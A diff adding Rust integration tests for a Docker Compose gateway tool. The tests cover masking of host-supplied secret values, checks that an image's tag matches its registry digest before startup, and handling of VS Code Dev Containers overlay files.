+        .env("FAKE_RUNNING_IMAGES", "sekimore-gw\tcid123\n")
+        .env("FAKE_BUILT_HERE", "1")
+        .output()
+        .unwrap();
+    let (stdout, stderr) = text(&out);
+    assert_eq!(out.status.code(), Some(1), "{stdout}{stderr}");
+    assert!(
+        stderr.contains("its image did not come from its registry"),
+        "{stderr}"
+    );
+}
+
+/// #741 (re-review): a host value with a quote or a backslash in it, in a setting shown as JSON
+/// (where it is escaped), is hidden all the same.
+#[test]
+fn a_host_value_with_a_quote_is_hidden_in_json_too() {
+    let f = fixture();
+    let secret = r#"q"uo\te-from-host"#;
+    let merged = compose_with(|v| {
+        v["services"]["sekimore-gw"]["logging"] =
+            serde_json::json!({"driver": "json-file", "options": {"tag": secret}});
+    });
+    let raw =
+        r#"{"services":{"sekimore-gw":{"logging":{"options":{"tag":"${SGW_TEST_QUOTED}"}}}}}"#;
+    let out = unsafe_cmd(&f, &["recreate", "--no-unlock"], "baseline.json")
+        // the fake prints it with printf %b, which takes one backslash of two
+        .env("FAKE_COMPOSE_JSON", merged.replace('\\', "\\\\"))
+        .env("FAKE_RAW_JSON", raw)
+        .env("SGW_TEST_QUOTED", secret)
+        .output()
+        .unwrap();
+    let (stdout, stderr) = text(&out);
+    assert_eq!(out.status.code(), Some(1), "{stdout}{stderr}");
+    assert!(stderr.contains("(hidden "), "{stderr}");
+    let log = log(&f);
+    for form in ["q\"uo", "q\\\"uo", "uo\\te", "uo\\\\te"] {
+        assert!(!stderr.contains(form), "{form}: {stderr}");
+        assert!(!log.contains(form), "{form} reached docker: {log}");
+    }
+}
+
+/// #741 (final review): before `up`, the tags sgw's services run must be their registry's: a
+/// Rebuild that did not go through sgw can leave an image built here under the gateway's tag.
+/// Pulled when not; nothing is done when the pull does not put it back.
+#[test]
+fn the_gateways_tag_is_the_registrys_before_up() {
+    let f = fixture();
+    let out = unsafe_cmd(&f, &["recreate", "--no-unlock"], "baseline.json")
+        .env("FAKE_NO_DIGEST_UNTIL_PULL", "1")
+        .output()
+        .unwrap();
+    assert!(out.status.success(), "{}", text(&out).1);
+    let said = log(&f);
+    let pulled = said
+        .find("pull --quiet ghcr.io/amakata/sekimore-gw:0.3.2-beta.6")
+        .expect(&said);
+    assert!(pulled < said.find(" up -d").expect(&said), "{said}");
+
+    let f = fixture();
+    let out = unsafe_cmd(&f, &["recreate", "--no-unlock"], "baseline.json")
+        .env("FAKE_NO_DIGEST", "1")
+        .output()
+        .unwrap();
+    let (stdout, stderr) = text(&out);
+    assert_eq!(out.status.code(), Some(1), "{stdout}{stderr}");
+    assert!(
+        stderr.contains(
+            "ghcr.io/amakata/sekimore-gw:0.3.2-beta.6 has no digest of its registry's on this host"
+        ),
+        "{stderr}"
+    );
+    assert!(!log(&f).contains(" up -d"), "{}", log(&f));
+}
+
+/// #741 (final review): a host value with spaces in a string command is split into words by
+/// Compose; it is hidden whole all the same.
+#[test]
+fn a_host_value_split_into_a_commands_words_is_hidden() {
+    let f = fixture();
+    let merged = compose_with(|v| {
+        v["services"]["sekimore-gw"]["command"] =
+            serde_json::json!(["--x=alpha", "bravo", "charlie-end"]);
+    });
+    let raw = r#"{"services":{"sekimore-gw":{"command":"--x=${SGW_TEST_SPLIT}-end"}}}"#;
+    let out = unsafe_cmd(&f, &["recreate", "--no-unlock"], "baseline.json")
+        .env("FAKE_COMPOSE_JSON", &merged)
+        .env("FAKE_RAW_JSON", raw)
+        .env("SGW_TEST_SPLIT", "alpha  bravo charlie")
+        .output()
+        .unwrap();
+    let (stdout, stderr) = text(&out);
+    assert_eq!(out.status.code(), Some(1), "{stdout}{stderr}");
+    assert!(
+        stderr.contains("  + sekimore-gw command \"--x=(hidden "),
+        "{stderr}"
+    );
+    assert!(stderr.contains(")-end"), "{stderr}");
+    let log = log(&f);
+    for w in ["alpha", "bravo", "charlie"] {
+        assert!(!stderr.contains(w), "{w}: {stderr}");
+        assert!(!log.contains(w), "{w} reached docker: {log}");
+    }
+}
+
+/// The overlays Dev Containers writes for dev, as it writes them (VS Code on a Mac, a compose
+/// with features): its build with features, and its entrypoint, labels and `vscode` volume.
+fn dev_containers_overlays(dir: &Path, project: &Path) -> (PathBuf, PathBuf) {
+    std::fs::create_dir_all(dir).unwrap();
+    let build = dir.join("docker-compose.devcontainer.build-1796603289480.yml");
+    std::fs::write(
+        &build,
+        format!(
+            "services:\n  'dev':\n    build:\n      dockerfile: /var/folders/sk/x/T/devcontainercli/container-features/0.91.0-1796603289479/Dockerfile-with-features\n      args:\n        - BUILDKIT_INLINE_CACHE=1\n        - _DEV_CONTAINERS_BASE_IMAGE=dev_container_auto_added_stage_label\n      context: {}\n",
+            project.join(".devcontainer").display()
+        ),
+    )
+    .unwrap();
+    let features = dir.join(
+        "docker-compose.devcontainer.containerFeatures-1796603383225-0d3c5e8a-1111-2222-3333-444455556666.yml",
+    );
+    std::fs::write(
+        &features,
+        format!(
+            "services:\n  'dev':\n    entrypoint: [\"/bin/sh\", \"-c\", \"echo Container started\\n\\\n      trap \\\"exit 0\\\" 15\\n\\\n      exec \\\"$$@\\\"\\n\\\n      while sleep 1 & wait $$!; do :; done\", \"-\"]\n    labels:\n      - devcontainer.local_folder={}\n      - devcontainer.config_file={}/.devcontainer/devcontainer.json\n    volumes:\n      - vscode:/vscode\nvolumes:\n  vscode:\n    external: true\n",
+            project.display(),
+            project.display()
+        ),
+    )
+    .unwrap();
+    (build, features)
+}
+
+/// #741 (operator's check): a stack Dev Containers made lists its own overlays in the gateway's
+/// labels. What they add (a Dockerfile with features in a temporary directory, the `vscode`
+/// volume) is not the project's: `recreate` after a Rebuild asks nothing, run after run. A file
+/// by the same name in the project is read as any other.
+#[test]
+fn dev_containers_own_overlays_ask_nothing() {
+    let f = fixture();
+    let data = f
+        ._tmp
+        .path()
+        .join("Library/Application Support/Code/User/globalStorage/ms-vscode-remote.remote-containers/data/docker-compose");
+    let (build, features) = dev_containers_overlays(&data, &f.project);
+    // what Compose says once they are read: dev's build and the vscode volume
+    let overlaid = compose_with(|v| {
+        v["services"]["dev"]["build"]["dockerfile"] = serde_json::json!(
+            "/var/folders/sk/x/T/devcontainercli/container-features/0.91.0-1796603289479/Dockerfile-with-features"
+        );
+        v["services"]["dev"]["volumes"]
+            .as_array_mut()
+            .unwrap()
+            .push(serde_json::json!({"type": "volume", "source": "vscode", "target": "/vscode"}));
+        v["volumes"]["vscode"] = serde_json::json!({"name": "vscode", "external": true});
+    });
+    let labels = |extra: &[&Path]| {
+        let mut l = vec![
+            f.project
+                .join(".devcontainer/docker-compose.yml")
+                .display()
+                .to_string(),
+            f.project
+                .join(".devcontainer/docker-compose.relay.yml")
+                .display()
+                .to_string(),
+        ];
+        l.extend(extra.iter().map(|p| p.display().to_string()));
+        l.join(",")
+    };
+    for run in 0..2 {
+        let out = unsafe_cmd(&f, &["recreate", "--no-unlock"], "baseline.json")
+            .env("FAKE_CONFIG_FILES", labels(&[&build, &features]))
+            .env("FAKE_COMPOSE_JSON_OVERLAY", &overlaid)
+            .output()
+            .unwrap();
+        let (stdout, stderr) = text(&out);
+        assert!(out.status.success(), "run {run}: {stdout}{stderr}");
+        assert!(!stderr.contains("weaken isolation"), "run {run}: {stderr}");
+        let log = log(&f);
+        assert!(
+            !log.lines()
+                // the check's reads (every profile on); listing the sidecars reads all
+                .any(|l| l.contains("docker-compose.devcontainer.")
+                    && l.contains("--profile *")
+                    && l.contains("config --format json")),
+            "{log}"
+        );
+        // the stack is still brought up with them
+        assert!(
+            log.lines()
+                .any(|l| l.contains(" up -d") && l.contains(&build.display().to_string())),
+            "{log}"
+        );
+        fresh_log(&f);
+    }
+    // the same name in the project: read, and asked about
+    let (inside, _) =
+        dev_containers_overlays(&f.project.join(".devcontainer/docker-compose"), &f.project);
+    let out = unsafe_cmd(&f, &["recreate", "--no-unlock"], "baseline.json")
+        .env("FAKE_CONFIG_FILES", labels(&[&inside]))
+        .env("FAKE_COMPOSE_JSON_OVERLAY", &overlaid)
+        .output()
+        .unwrap();
+    let (stdout, stderr) = text(&out);
+    assert_eq!(out.status.code(), Some(1), "{stdout}{stderr}");
+    assert!(
+        stderr
+            .contains("  + dev volumes vscode {\"external\":true,\"name\":\"vscode\"}:/vscode:rw"),
+        "{stderr}"
     );
 }
